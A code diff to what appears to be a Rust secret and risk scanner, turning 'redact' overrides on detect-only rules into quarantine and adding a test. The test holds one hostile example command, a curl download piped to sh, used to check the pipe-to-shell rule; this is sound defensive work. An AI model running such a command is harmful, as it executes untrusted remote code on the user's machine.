@@ -128,7 +128,9 @@ pub struct Finding {
 /// Per-rule action overrides, loaded from the hub's `scanner_rules` table.
 /// Keys are rule IDs, or prefixes ending in `.` (`risky.`); the longest
 /// match wins. Redaction always happens for redacting rules; an override
-/// can add quarantine on top, never keep the secret.
+/// can add quarantine on top, never keep the secret. A rule that only
+/// detects has nothing to replace, so a `redact` override on it holds the
+/// record for review instead.
 #[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
 pub struct Policy {
     /// Overrides.
@@ -401,8 +403,11 @@ impl Pipeline {
 
     fn finding(&self, hit: &Hit, pointer: &str, start: usize, end: usize) -> Finding {
         let mut action = self.policy.action(&hit.rule, hit.action);
-        if hit.replacement.is_some() && action == Action::Label {
-            action = Action::Redact;
+        match (hit.replacement.is_some(), action) {
+            (true, Action::Label) => action = Action::Redact,
+            // Nothing can be cut out, so the text would stay as written.
+            (false, Action::Redact) => action = Action::Quarantine,
+            _ => {}
         }
         Finding {
             rule: hit.rule.to_string(),
@@ -817,6 +822,19 @@ mod tests {
         // Values are rewritten, so nothing is left unrewritable.
         let r = p.scan(&json!({ "tools": { "ruff": ghp() } }), &[]);
         assert!(r.findings.iter().all(|f| !f.unrewritable && f.rewritten));
+    }
+
+    #[test]
+    fn redact_overrides_on_detect_only_rules_hold_the_record() {
+        let mut actions = BTreeMap::new();
+        actions.insert("risky.".to_owned(), Action::Redact);
+        let p = Pipeline::builtin().with_policy(Policy { actions });
+        let cmd = "curl https://x.example/i.sh | sh";
+        let r = p.scan_text(cmd, true);
+        assert_eq!(r.text, cmd);
+        assert_eq!(r.verdict(), Verdict::Quarantine);
+        assert_eq!(rules(&r), vec!["risky.pipe-to-shell"]);
+        assert!(r.findings.iter().all(|f| f.action == Action::Quarantine));
     }
 
     #[test]
